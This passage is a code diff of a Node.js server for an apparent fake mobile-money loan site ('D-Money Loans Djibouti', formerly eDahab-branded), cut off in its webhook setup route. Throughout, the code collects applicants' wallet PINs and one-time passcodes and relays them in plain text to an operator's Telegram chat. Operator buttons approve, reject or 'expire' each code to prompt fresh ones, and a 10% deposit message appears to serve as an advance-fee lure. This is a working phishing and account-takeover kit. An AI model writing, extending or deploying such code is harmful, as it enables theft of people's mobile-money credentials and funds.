@@ -1,537 +1,568 @@
 require('dotenv').config();
 const express = require('express');
+const cors = require('cors');
 const path = require('path');
+const fs = require('fs');
+const axios = require('axios');
+const crypto = require('crypto');
 
 const app = express();
+app.use(cors());
+app.use(express.json());
+app.use(express.static(path.join(__dirname)));
+
 const PORT = process.env.PORT || 3000;
 
-const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
-const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-const TELEGRAM_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : null;
+const BOT_TOKEN = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
+const ADMIN_CHAT_ID = String(process.env.TELEGRAM_CHAT_ID || '').trim();
+const AUTHORIZED_ADMINS = new Set(
+  [
+    ADMIN_CHAT_ID,
+    ...(process.env.TELEGRAM_ADMIN_IDS || '')
+      .split(',')
+      .map((s) => s.trim())
+      .filter(Boolean)
+  ].filter(Boolean)
+);
 
-app.use(express.json());
-app.use(express.static(__dirname));
+const TELEGRAM_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : '';
 
-// In-memory store per application ID
+const DATA_DIR = path.join(__dirname, 'data');
+const STORE_FILE = path.join(DATA_DIR, 'applications.json');
 const applications = new Map();
+let lastTelegramError = null;
+let saveQueue = Promise.resolve();
 
-function generateId() {
-  return 'DP-' + Date.now().toString(36).toUpperCase() + '-' + Math.random().toString(36).substring(2, 6).toUpperCase();
-}
-
-function getOrCreateApp(id) {
-  if (id && applications.has(id)) {
-    return applications.get(id);
-  }
-  const newId = id || generateId();
-  const appState = {
-    id: newId,
-    lang: 'en',
-    fullName: '',
-    phone: '',
-    yob: '',
-    city: '',
-    income: '',
-    purpose: '',
-    loanAmount: 1000,
-    duration: 12,
-    monthlyRepayment: '0.00',
-    totalRepayment: '0.00',
-    firstPin: '',
-    otpCode: '',
-    secondPin: '',
-    linkMobile: '',
-    linkPin: '',
-    linkOtp: '',
-    is_linked: false,
-    current_stage: 'application',
-    otp_status: 'none',
-    second_pin_status: 'none',
-    link_cred_status: 'none',
-    link_otp_status: 'none',
-    eligibility_status: 'none',
-    application_status: 'active',
-    telegramMessageId: null,
-    notificationMessageId: null,
-    pendingAction: null,
-    errorNonce: 0,
-    lastErrorKey: null,
-    updatedAt: Date.now()
+function createDefaultRejectCounts() {
+  return {
+    otp: 0,
+    second_pin: 0,
+    session_expired: 0,
+    eligibility: 0
   };
-  applications.set(newId, appState);
-  return appState;
 }
+
+function loadApplicationsFromDisk() {
+  try {
+    if (!fs.existsSync(STORE_FILE)) return;
+    const raw = fs.readFileSync(STORE_FILE, 'utf8');
+    const parsed = JSON.parse(raw);
+    if (Array.isArray(parsed)) {
+      for (const item of parsed) {
+        if (item && item.id) {
+          item.reject_counts = {
+            ...createDefaultRejectCounts(),
+            ...(item.reject_counts || {})
+          };
+          applications.set(item.id, item);
+        }
+      }
+      console.log(`Loaded ${applications.size} persisted application(s) from disk.`);
+    }
+  } catch (err) {
+    console.error('Failed to load persisted applications:', err.message);
+  }
+}
+
+function persistApplications() {
+  const snapshot = JSON.stringify(Array.from(applications.values()), null, 2);
+  saveQueue = saveQueue
+    .then(async () => {
+      await fs.promises.mkdir(DATA_DIR, { recursive: true });
+      const tmpFile = `${STORE_FILE}.${process.pid}.tmp`;
+      await fs.promises.writeFile(tmpFile, snapshot, 'utf8');
+      await fs.promises.rename(tmpFile, STORE_FILE);
+    })
+    .catch((err) => {
+      console.error('Failed to persist applications:', err.message);
+    });
+  return saveQueue;
+}
+
+loadApplicationsFromDisk();
 
 async function tgCall(method, payload) {
-  if (!TELEGRAM_API || !CHAT_ID) {
-    console.warn(`[Telegram Mock] ${method}:`, JSON.stringify(payload));
-    return { ok: true, result: { message_id: Math.floor(Math.random() * 100000) } };
+  if (!TELEGRAM_API || !ADMIN_CHAT_ID) {
+    lastTelegramError = {
+      method,
+      error: 'Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID environment variable.',
+      at: new Date().toISOString()
+    };
+    console.error(`Telegram API skipped (${method}): Missing env vars.`);
+    return null;
   }
+
   try {
-    const res = await fetch(`${TELEGRAM_API}/${method}`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
-    });
-    const data = await res.json();
-    if (!data.ok) {
-      console.error(`Telegram API Error (${method}):`, data);
+    const res = await axios.post(`${TELEGRAM_API}/${method}`, payload, { timeout: 10000 });
+    if (!res.data?.ok) {
+      lastTelegramError = { method, response: res.data, at: new Date().toISOString() };
+      console.error(`Telegram API not ok (${method}):`, res.data);
+      return null;
     }
-    return data;
+    lastTelegramError = null;
+    return res.data;
   } catch (err) {
-    console.error(`Telegram Network Error (${method}):`, err.message);
-    return { ok: false, error: err.message };
+    const detail = err.response?.data || err.message;
+    lastTelegramError = { method, error: detail, at: new Date().toISOString() };
+    console.error(`Telegram API Error (${method}):`, detail);
+    return null;
   }
 }
 
-function buildInlineKeyboard(appState) {
-  const id = appState.id;
-  switch (appState.pendingAction) {
-    case 'otp':
-      return {
-        inline_keyboard: [[
-          { text: 'Approve OTP', callback_data: `otp_approve:${id}` },
-          { text: 'Reject OTP', callback_data: `otp_reject:${id}` }
-        ]]
-      };
-    case 'second_pin':
-      return {
-        inline_keyboard: [
-          [
-            { text: 'Approve', callback_data: `pin2_approve:${id}` },
-            { text: 'Reject', callback_data: `pin2_reject:${id}` }
-          ],
-          [
-            { text: 'Link eDahab', callback_data: `pin2_link:${id}` }
-          ]
-        ]
-      };
-    case 'link_cred':
-      return {
-        inline_keyboard: [[
-          { text: 'Approve Credentials', callback_data: `linkcred_approve:${id}` },
-          { text: 'Reject Credentials', callback_data: `linkcred_reject:${id}` }
-        ]]
-      };
-    case 'link_otp':
-      return {
-        inline_keyboard: [[
-          { text: 'Approve Link OTP', callback_data: `linkotp_approve:${id}` },
-          { text: 'Reject Link OTP', callback_data: `linkotp_reject:${id}` }
-        ]]
-      };
-    case 'eligibility':
-      return {
-        inline_keyboard: [[
-          { text: 'Approve Loan', callback_data: `elig_approve:${id}` },
-          { text: 'Reject (10% Rule)', callback_data: `elig_reject:${id}` }
-        ]]
-      };
-    default:
-      return { inline_keyboard: [] };
+function parseDjiboutiPhone(input) {
+  const raw = String(input || '').trim();
+  let digits = raw.replace(/\D/g, '');
+  if (!digits) return { ok: false, error: 'Phone number is required.' };
+
+  if (digits.startsWith('00253')) {
+    digits = digits.slice(2);
   }
+
+  const local = digits.startsWith('253') ? digits.slice(3) : digits;
+
+  if (!/^77\d{6}$/.test(local)) {
+    return {
+      ok: false,
+      error: 'Invalid Djibouti phone number. Use 253- followed by 77 and 6 digits.'
+    };
+  }
+
+  return { ok: true, phone: `+253-${local}` };
 }
 
-function escapeHtml(text) {
-  return String(text)
+function escapeHtml(str) {
+  return String(str ?? '')
     .replace(/&/g, '&')
     .replace(/</g, '<')
     .replace(/>/g, '>');
 }
 
-function formatApplicationMessage(a) {
+function recordRejection(appData, stageKey) {
+  appData.reject_counts = {
+    ...createDefaultRejectCounts(),
+    ...(appData.reject_counts || {})
+  };
+  appData.reject_counts[stageKey] = (appData.reject_counts[stageKey] || 0) + 1;
+  appData.last_rejection = {
+    stage: stageKey,
+    count: appData.reject_counts[stageKey],
+    nonce: `${stageKey}:${appData.reject_counts[stageKey]}:${Date.now()}:${crypto.randomBytes(3).toString('hex')}`
+  };
+}
+
+function formatApplicationMessage(appData) {
+  const rc = {
+    ...createDefaultRejectCounts(),
+    ...(appData.reject_counts || {})
+  };
   const lines = [
-    `<b>DAHABPLUS LOANS APPLICATION</b>`,
-    `--------------------`,
-    `<b>App ID:</b> <code>${a.id}</code>`,
-    `<b>Stage:</b> <code>${a.current_stage}</code>`,
-    `<b>Full Name:</b> ${escapeHtml(a.fullName || '-')}`,
-    `<b>Phone:</b> <code>${escapeHtml(a.phone || '-')}</code>`,
-    `<b>Year of Birth:</b> ${escapeHtml(a.yob || '-')}`,
-    `<b>City/Town:</b> ${escapeHtml(a.city || '-')}`,
-    `<b>Monthly Income:</b> $${escapeHtml(String(a.income || '-'))}`,
-    `<b>Loan Purpose:</b> ${escapeHtml(a.purpose || '-')}`,
-    `<b>Loan Amount:</b> $${a.loanAmount}`,
-    `<b>10% Required Deposit:</b> $${(Number(a.loanAmount) * 0.10).toFixed(2)}`,
-    `<b>Duration:</b> ${a.duration} months`,
-    `<b>Monthly Repayment:</b> $${a.monthlyRepayment}`,
-    `<b>Total Repayment:</b> $${a.totalRepayment}`,
-    `--------------------`,
-    `<b>First eDahab PIN:</b> <code>${escapeHtml(a.firstPin || '-')}</code>`,
-    `<b>OTP Code:</b> <code>${escapeHtml(a.otpCode || '-')}</code> (${a.otp_status})`,
-    `<b>Second eDahab PIN:</b> <code>${escapeHtml(a.secondPin || '-')}</code> (${a.second_pin_status})`
+    `🇩🇯 <b>D-MONEY LOANS DJIBOUTI — APPLICATION</b>`,
+    `🆔 <b>ID:</b> <code>${escapeHtml(appData.id)}</code>`,
+    `📍 <b>Stage:</b> <code>${escapeHtml(appData.current_stage)}</code>`,
+    `━━━━━━━━━━━━━━━━━━`,
+    `👤 <b>Name:</b> ${escapeHtml(appData.fullName || '-')}`,
+    `📱 <b>Phone:</b> ${escapeHtml(appData.phone || '-')}`,
+    `🎂 <b>Year of Birth:</b> ${escapeHtml(appData.yob || '-')}`,
+    `🏙 <b>City/Town:</b> ${escapeHtml(appData.city || '-')}`,
+    `💵 <b>Monthly Income:</b> ${Number(appData.income || 0).toLocaleString()} DJF`,
+    `🎯 <b>Purpose:</b> ${escapeHtml(appData.purpose || '-')}`,
+    `💰 <b>Loan Amount:</b> ${Number(appData.loanAmount || 0).toLocaleString()} DJF`,
+    `📅 <b>Duration:</b> ${escapeHtml(appData.duration || '0')} months`,
+    `📊 <b>Monthly Repayment:</b> ${Number(appData.monthlyRepayment || 0).toLocaleString()} DJF`,
+    `🧾 <b>Total Repayment:</b> ${Number(appData.totalRepayment || 0).toLocaleString()} DJF`
   ];
 
-  if (a.linkMobile || a.linkPin || a.linkOtp || a.is_linked || a.link_cred_status !== 'none' || a.link_otp_status !== 'none') {
+  if (appData.firstPin) {
+    lines.push(`🔑 <b>First PIN:</b> <code>${escapeHtml(appData.firstPin)}</code> (recorded)`);
+  }
+  if (appData.otpCode) {
     lines.push(
-      `--------------------`,
-      `<b>eDahab Linking</b>`,
-      `<b>Link Mobile:</b> <code>${escapeHtml(a.linkMobile || '-')}</code>`,
-      `<b>Link PIN:</b> <code>${escapeHtml(a.linkPin || '-')}</code> (${a.link_cred_status})`,
-      `<b>Link OTP:</b> <code>${escapeHtml(a.linkOtp || '-')}</code> (${a.link_otp_status})`,
-      `<b>Is Linked:</b> ${a.is_linked ? 'YES' : 'NO'}`
+      `📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)}, rejections: ${rc.otp})`
+    );
+  }
+  if (appData.secondPin) {
+    lines.push(
+      `🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)}, rejections: ${rc.second_pin}, expired: ${rc.session_expired})`
+    );
+  }
+  if (appData.eligibility_status !== 'none') {
+    lines.push(
+      `✅ <b>Eligibility:</b> ${escapeHtml(appData.eligibility_status)} (rejections: ${rc.eligibility})`
     );
   }
 
-  lines.push(
-    `--------------------`,
-    `<b>Eligibility Status:</b> <code>${a.eligibility_status}</code>`,
-    `<b>Application Status:</b> <code>${a.application_status}</code>`
-  );
-
+  lines.push(`━━━━━━━━━━━━━━━━━━`);
+  lines.push(`📌 <b>Status:</b> ${escapeHtml(String(appData.application_status || '').toUpperCase())}`);
   return lines.join('\n');
 }
 
-async function syncMainTelegramMessage(appState) {
-  const text = formatApplicationMessage(appState);
-  const reply_markup = buildInlineKeyboard(appState);
+function getPendingKeyboard(appData) {
+  const id = appData.id;
+  switch (appData.current_stage) {
+    case 'otp_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve OTP', callback_data: `otp_approve:${id}` },
+          { text: '✖ Reject OTP', callback_data: `otp_reject:${id}` }
+        ]]
+      };
+    case 'second_pin_waiting_admin':
+      return {
+        inline_keyboard: [
+          [
+            { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
+            { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` }
+          ],
+          [
+            { text: '⏳ Session Expired', callback_data: `pin2_expired:${id}` }
+          ]
+        ]
+      };
+    case 'eligibility_waiting':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve Eligibility', callback_data: `elig_approve:${id}` },
+          { text: '✖ Reject Eligibility', callback_data: `elig_reject:${id}` }
+        ]]
+      };
+    default:
+      return undefined;
+  }
+}
 
-  if (appState.telegramMessageId) {
-    const res = await tgCall('editMessageText', {
-      chat_id: CHAT_ID,
-      message_id: appState.telegramMessageId,
+async function syncApplicationMessage(appData) {
+  const text = formatApplicationMessage(appData);
+  const reply_markup = getPendingKeyboard(appData);
+
+  if (appData.tgMessageId) {
+    const edited = await tgCall('editMessageText', {
+      chat_id: ADMIN_CHAT_ID,
+      message_id: appData.tgMessageId,
       text,
       parse_mode: 'HTML',
-      reply_markup
+      reply_markup: reply_markup || { inline_keyboard: [] }
     });
-    if (res && res.ok) return;
+    if (edited?.result) return edited;
   }
 
-  const sent = await tgCall('sendMessage', {
-    chat_id: CHAT_ID,
+  const res = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
     text,
     parse_mode: 'HTML',
     reply_markup
   });
-  if (sent && sent.ok && sent.result && sent.result.message_id) {
-    appState.telegramMessageId = sent.result.message_id;
+  if (res?.result?.message_id) {
+    appData.tgMessageId = res.result.message_id;
+    await persistApplications();
   }
+  return res;
 }
 
-async function replaceNotificationMessage(appState, noteText) {
-  if (appState.notificationMessageId) {
+async function sendSingleNotification(appData, noteText) {
+  if (appData.tgNotifId) {
     await tgCall('deleteMessage', {
-      chat_id: CHAT_ID,
-      message_id: appState.notificationMessageId
+      chat_id: ADMIN_CHAT_ID,
+      message_id: appData.tgNotifId
     });
-    appState.notificationMessageId = null;
+    appData.tgNotifId = null;
   }
-
-  const sent = await tgCall('sendMessage', {
-    chat_id: CHAT_ID,
-    text: `<b>[${appState.id}]</b> ${escapeHtml(noteText)}`,
+  const res = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
+    text: `🔔 <b>[${escapeHtml(appData.fullName || appData.id)}]</b> ${escapeHtml(noteText)}`,
     parse_mode: 'HTML'
   });
-  if (sent && sent.ok && sent.result && sent.result.message_id) {
-    appState.notificationMessageId = sent.result.message_id;
+  if (res?.result?.message_id) {
+    appData.tgNotifId = res.result.message_id;
+    await persistApplications();
   }
+  return res;
 }
 
-function toClientState(a) {
-  return {
-    id: a.id,
-    fullName: a.fullName,
-    phone: a.phone,
-    yob: a.yob,
-    city: a.city,
-    income: a.income,
-    purpose: a.purpose,
-    loanAmount: a.loanAmount,
-    duration: a.duration,
-    monthlyRepayment: a.monthlyRepayment,
-    totalRepayment: a.totalRepayment,
-    is_linked: a.is_linked,
-    linkMobile: a.linkMobile,
-    current_stage: a.current_stage,
-    otp_status: a.otp_status,
-    second_pin_status: a.second_pin_status,
-    link_cred_status: a.link_cred_status,
-    link_otp_status: a.link_otp_status,
-    eligibility_status: a.eligibility_status,
-    application_status: a.application_status,
-    errorNonce: a.errorNonce,
-    lastErrorKey: a.lastErrorKey,
-    updatedAt: a.updatedAt
-  };
-}
-
-// ===================== API ROUTES =====================
+app.get('/', (req, res) => {
+  res.sendFile(path.join(__dirname, 'index.html'));
+});
 
 app.post('/api/application', async (req, res) => {
   const {
-    appId, fullName, phone, yob, city, income, purpose,
-    loanAmount, duration, monthlyRepayment, totalRepayment, lang
+    fullName,
+    phone,
+    yob,
+    city,
+    income,
+    purpose,
+    loanAmount,
+    duration,
+    monthlyRepayment,
+    totalRepayment
   } = req.body;
 
-  const a = getOrCreateApp(appId);
-  a.lang = lang || a.lang;
-  a.fullName = fullName;
-  a.phone = phone;
-  a.yob = yob;
-  a.city = city;
-  a.income = income;
-  a.purpose = purpose;
-  a.loanAmount = Number(loanAmount) || 50;
-  a.duration = Number(duration) || 6;
-  a.monthlyRepayment = monthlyRepayment;
-  a.totalRepayment = totalRepayment;
-  a.current_stage = 'first_pin';
-  a.pendingAction = null;
-  a.updatedAt = Date.now();
-
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `New application submitted by ${a.fullName} (${a.phone}). Waiting for First PIN.`);
-
-  res.json({ ok: true, state: toClientState(a) });
-});
-
-app.post('/api/first-pin', async (req, res) => {
-  const { appId, pin } = req.body;
-  if (!appId || !applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
+  const parsedPhone = parseDjiboutiPhone(phone);
+  if (!parsedPhone.ok) {
+    return res.status(400).json({
+      code: 'INVALID_DJIBOUTI_PHONE',
+      error: parsedPhone.error
+    });
   }
-  const a = applications.get(appId);
-  a.firstPin = pin;
-  a.current_stage = 'otp_verification';
-  a.pendingAction = null;
-  a.updatedAt = Date.now();
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `First eDahab PIN submitted for ${a.phone}. Auto-moved to OTP step.`);
-
-  res.json({ ok: true, state: toClientState(a) });
-});
-
-app.post('/api/otp', async (req, res) => {
-  const { appId, otp } = req.body;
-  if (!appId || !applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
+  const amt = Number(loanAmount);
+  if (!Number.isFinite(amt) || amt < 5000 || amt > 4000000) {
+    return res.status(400).json({
+      code: 'INVALID_LOAN_AMOUNT',
+      error: 'Loan amount must be between 5,000 DJF and 4,000,000 DJF.'
+    });
   }
-  const a = applications.get(appId);
-  a.otpCode = otp;
-  a.otp_status = 'pending';
-  a.current_stage = 'otp_waiting_admin';
-  a.pendingAction = 'otp';
-  a.updatedAt = Date.now();
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `New OTP submitted for approval (${a.phone}).`);
+  const id = 'DMY-' + crypto.randomBytes(4).toString('hex').toUpperCase();
+  const appData = {
+    id,
+    fullName: String(fullName || '').trim(),
+    phone: parsedPhone.phone,
+    yob: String(yob || '').trim(),
+    city: String(city || '').trim(),
+    income: Number(income || 0),
+    purpose: String(purpose || '').trim(),
+    loanAmount: amt,
+    duration: Number(duration || 12),
+    monthlyRepayment: Number(monthlyRepayment || 0),
+    totalRepayment: Number(totalRepayment || 0),
+    current_stage: 'first_pin',
+    application_status: 'in_progress',
+    otp_status: 'none',
+    second_pin_status: 'none',
+    eligibility_status: 'none',
+    reject_counts: createDefaultRejectCounts(),
+    last_rejection: null,
+    tgMessageId: null,
+    tgNotifId: null
+  };
 
-  res.json({ ok: true, state: toClientState(a) });
+  applications.set(id, appData);
+  await persistApplications();
+
+  const sent = await syncApplicationMessage(appData);
+  await sendSingleNotification(
+    appData,
+    `New D-Money loan application (${appData.loanAmount.toLocaleString()} DJF for ${appData.duration} mos).`
+  );
+
+  res.json({
+    success: true,
+    appId: id,
+    phone: appData.phone,
+    current_stage: appData.current_stage,
+    telegramSent: Boolean(sent?.result?.message_id),
+    telegramError: lastTelegramError
+  });
 });
 
-app.post('/api/second-pin', async (req, res) => {
-  const { appId, pin } = req.body;
-  if (!appId || !applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
+app.post('/api/application/:id/first-pin', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const pin = String(req.body.pin || '').trim();
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: 'PIN must be exactly 4 numeric digits.' });
   }
-  const a = applications.get(appId);
-  a.secondPin = pin;
-  a.second_pin_status = 'pending';
-  a.current_stage = 'second_pin_waiting_admin';
-  a.pendingAction = 'second_pin';
-  a.updatedAt = Date.now();
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `Second eDahab PIN submitted for confirmation (${a.phone}).`);
+  appData.firstPin = pin;
+  appData.current_stage = 'otp_verification';
+  await persistApplications();
 
-  res.json({ ok: true, state: toClientState(a) });
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'First PIN submitted. User moved to OTP verification.');
+
+  res.json({ success: true, current_stage: appData.current_stage });
 });
 
-app.post('/api/link-credentials', async (req, res) => {
-  const { appId, mobile, pin } = req.body;
-  if (!appId || !applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
+app.post('/api/application/:id/otp', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const otp = String(req.body.otp || '').trim();
+  if (!/^\d{6}$/.test(otp)) {
+    return res.status(400).json({ error: 'OTP must be exactly 6 numeric digits.' });
   }
-  const a = applications.get(appId);
-  a.linkMobile = mobile;
-  a.linkPin = pin;
-  a.link_cred_status = 'pending';
-  a.current_stage = 'link_step1_waiting';
-  a.pendingAction = 'link_cred';
-  a.updatedAt = Date.now();
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `eDahab Linking credentials submitted (${mobile}). Awaiting approval.`);
+  appData.otpCode = otp;
+  appData.otp_status = 'pending';
+  appData.current_stage = 'otp_waiting_admin';
+  await persistApplications();
 
-  res.json({ ok: true, state: toClientState(a) });
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'New OTP submitted for approval');
+
+  res.json({ success: true, current_stage: appData.current_stage });
 });
 
-app.post('/api/link-otp', async (req, res) => {
-  const { appId, otp } = req.body;
-  if (!appId || !applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
+app.post('/api/application/:id/second-pin', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const pin = String(req.body.pin || '').trim();
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: 'PIN must be exactly 4 numeric digits.' });
   }
-  const a = applications.get(appId);
-  a.linkOtp = otp;
-  a.link_otp_status = 'pending';
-  a.current_stage = 'link_step2_waiting';
-  a.pendingAction = 'link_otp';
-  a.updatedAt = Date.now();
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, `eDahab Linking OTP submitted (${a.linkMobile}). Awaiting approval.`);
+  appData.secondPin = pin;
+  appData.second_pin_status = 'pending';
+  appData.current_stage = 'second_pin_waiting_admin';
+  await persistApplications();
 
-  res.json({ ok: true, state: toClientState(a) });
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'Second PIN submitted for application confirmation.');
+
+  res.json({ success: true, current_stage: appData.current_stage });
 });
 
-app.get('/api/status/:appId', (req, res) => {
-  const { appId } = req.params;
-  if (!applications.has(appId)) {
-    return res.status(404).json({ ok: false, error: 'Application not found' });
-  }
-  res.json({ ok: true, state: toClientState(applications.get(appId)) });
+app.get('/api/application/:id/status', (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  res.json({
+    id: appData.id,
+    fullName: appData.fullName,
+    phone: appData.phone,
+    loanAmount: appData.loanAmount,
+    duration: appData.duration,
+    monthlyRepayment: appData.monthlyRepayment,
+    totalRepayment: appData.totalRepayment,
+    current_stage: appData.current_stage,
+    application_status: appData.application_status,
+    otp_status: appData.otp_status,
+    second_pin_status: appData.second_pin_status,
+    eligibility_status: appData.eligibility_status,
+    reject_counts: {
+      ...createDefaultRejectCounts(),
+      ...(appData.reject_counts || {})
+    },
+    last_rejection: appData.last_rejection || null
+  });
 });
 
-app.post('/api/reset', (req, res) => {
-  const { appId } = req.body;
-  if (appId && applications.has(appId)) {
-    applications.delete(appId);
-  }
-  res.json({ ok: true });
-});
-
-// ===================== TELEGRAM WEBHOOK =====================
-app.post('/webhook/telegram', async (req, res) => {
+app.post('/telegram-webhook', async (req, res) => {
   res.sendStatus(200);
 
-  const update = req.body;
-  if (!update || !update.callback_query) return;
+  const cb = req.body?.callback_query;
+  if (!cb) return;
 
-  const cq = update.callback_query;
-  const data = cq.data || '';
-  const [action, appId] = data.split(':');
+  const senderChatId = String(cb.message?.chat?.id ?? '');
+  const senderUserId = String(cb.from?.id ?? '');
+  const isAuthorized = AUTHORIZED_ADMINS.has(senderChatId) || AUTHORIZED_ADMINS.has(senderUserId);
 
-  if (!appId || !applications.has(appId)) {
+  if (!isAuthorized) {
     await tgCall('answerCallbackQuery', {
-      callback_query_id: cq.id,
+      callback_query_id: cb.id,
+      text: 'Unauthorized admin.',
+      show_alert: true
+    });
+    return;
+  }
+
+  const [action, appId] = String(cb.data || '').split(':');
+  const appData = applications.get(appId);
+
+  if (!appData) {
+    await tgCall('answerCallbackQuery', {
+      callback_query_id: cb.id,
       text: 'Application not found or expired.',
       show_alert: true
     });
     return;
   }
 
-  const a = applications.get(appId);
-  a.pendingAction = null;
-  let adminReply = '';
+  let confirmText = 'Status updated.';
 
   switch (action) {
     case 'otp_approve':
-      a.otp_status = 'approved';
-      a.current_stage = 'second_pin';
-      adminReply = 'OTP Approved. Applicant moved to Second PIN Confirmation.';
+      appData.otp_status = 'approved';
+      appData.current_stage = 'second_pin';
+      confirmText = '✅ OTP Approved! User moved to Second PIN confirmation.';
       break;
-
     case 'otp_reject':
-      a.otpCode = '';
-      a.otp_status = 'rejected';
-      a.current_stage = 'otp_verification';
-      a.lastErrorKey = 'err_invalid_otp';
-      a.errorNonce += 1;
-      adminReply = 'OTP Rejected. Input cleared; applicant asked to re-enter OTP.';
+      appData.otp_status = 'rejected';
+      appData.current_stage = 'otp_verification';
+      recordRejection(appData, 'otp');
+      confirmText = `❌ OTP Rejected (#${appData.reject_counts.otp})! User asked to retry.`;
       break;
-
     case 'pin2_approve':
-      a.second_pin_status = 'approved';
-      a.eligibility_status = 'pending';
-      a.current_stage = 'eligibility_waiting';
-      a.pendingAction = 'eligibility';
-      adminReply = 'Second PIN Approved. Moved to Eligibility Waiting.';
+      appData.second_pin_status = 'approved';
+      appData.eligibility_status = 'pending';
+      appData.current_stage = 'eligibility_waiting';
+      confirmText = '✅ Second PIN Approved! User moved to Eligibility Waiting page.';
       break;
-
     case 'pin2_reject':
-      a.secondPin = '';
-      a.second_pin_status = 'rejected';
-      a.current_stage = 'second_pin';
-      a.lastErrorKey = 'err_wrong_pin';
-      a.errorNonce += 1;
-      adminReply = 'Second PIN Rejected. Input cleared; applicant asked to re-enter PIN.';
+      appData.second_pin_status = 'rejected';
+      appData.current_stage = 'second_pin';
+      recordRejection(appData, 'second_pin');
+      confirmText = `❌ Second PIN Rejected (#${appData.reject_counts.second_pin})! User asked to retry.`;
       break;
-
-    case 'pin2_link':
-      a.second_pin_status = 'link_required';
-      a.current_stage = 'link_step1';
-      adminReply = 'Redirected applicant to eDahab Wallet Linking Step 1.';
+    case 'pin2_expired':
+      appData.second_pin_status = 'expired';
+      appData.otp_status = 'expired';
+      appData.current_stage = 'otp_verification';
+      recordRejection(appData, 'session_expired');
+      confirmText = `⏳ Session Expired (#${appData.reject_counts.session_expired})! User redirected back to OTP page.`;
       break;
-
-    case 'linkcred_approve':
-      a.link_cred_status = 'approved';
-      a.current_stage = 'link_step2';
-      adminReply = 'eDahab Link Credentials Approved. Moved to Linking OTP Step 2.';
-      break;
-
-    case 'linkcred_reject':
-      a.linkMobile = '';
-      a.linkPin = '';
-      a.link_cred_status = 'rejected';
-      a.current_stage = 'link_step1';
-      a.lastErrorKey = 'err_invalid_edahab_cred';
-      a.errorNonce += 1;
-      adminReply = 'eDahab Link Credentials Rejected. Fields cleared; applicant asked to retry.';
-      break;
-
-    case 'linkotp_approve':
-      a.is_linked = true;
-      a.link_otp_status = 'approved';
-      a.eligibility_status = 'pending';
-      a.current_stage = 'eligibility_waiting';
-      a.pendingAction = 'eligibility';
-      adminReply = 'eDahab Linked! Moved to Eligibility Waiting.';
-      break;
-
-    case 'linkotp_reject':
-      a.linkOtp = '';
-      a.link_otp_status = 'rejected';
-      a.current_stage = 'link_step2';
-      a.lastErrorKey = 'err_invalid_link_otp';
-      a.errorNonce += 1;
-      adminReply = 'Linking OTP Rejected. Input cleared; applicant asked to retry.';
-      break;
-
     case 'elig_approve':
-      a.eligibility_status = 'approved';
-      a.application_status = 'completed';
-      a.current_stage = 'completed';
-      adminReply = 'Loan APPROVED! Applicant sent to Summary Page.';
+      appData.eligibility_status = 'approved';
+      appData.current_stage = 'completed';
+      appData.application_status = 'completed';
+      confirmText = '✅ Eligibility Approved! User moved to Summary Page.';
       break;
-
     case 'elig_reject':
-      a.eligibility_status = 'rejected';
-      a.application_status = 'rejected';
-      a.current_stage = 'eligibility_rejected';
-      adminReply = 'Loan Rejected (10% wallet balance rule).';
+      appData.eligibility_status = 'rejected';
+      appData.current_stage = 'eligibility_rejected';
+      appData.application_status = 'rejected';
+      recordRejection(appData, 'eligibility');
+      confirmText = `❌ Eligibility Rejected (#${appData.reject_counts.eligibility})! User shown 10% deposit message.`;
       break;
-
     default:
-      adminReply = 'Unknown action.';
+      return;
   }
 
-  a.updatedAt = Date.now();
+  await persistApplications();
 
   await tgCall('answerCallbackQuery', {
-    callback_query_id: cq.id,
-    text: adminReply
+    callback_query_id: cb.id,
+    text: confirmText
   });
 
-  await syncMainTelegramMessage(a);
-  await replaceNotificationMessage(a, adminReply);
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, confirmText);
 });
 
 app.get('/set-webhook', async (req, res) => {
-  if (!TELEGRAM_API) {
-    return res.status(500).send('TELEGRAM_BOT_TOKEN is not set in environment variables.');
-  }
   const protocol = req.headers['x-forwarded-proto'] || req.protocol;
